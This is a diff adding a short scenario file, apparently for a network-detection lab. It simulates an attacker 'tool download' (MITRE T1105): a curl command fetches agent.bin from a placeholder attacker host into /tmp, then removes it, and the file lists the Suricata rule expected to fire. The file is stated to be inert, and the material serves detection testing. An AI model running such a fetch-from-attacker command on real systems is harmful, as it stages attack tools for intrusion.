@@ -1,0 +1,9 @@
+title: Tool download
+kind: attack
+technique: T1105
+description: The client fetches a file with a Linux program header. The file is inert padding.
+source: client-01
+target: attacker
+command: [curl, -s, -o, /tmp/agent.bin, "http://{attacker}:8080/tools/agent.bin"]
+cleanup: [rm, -f, /tmp/agent.bin]
+expect: { suricata: [9000003], zeek: [] }
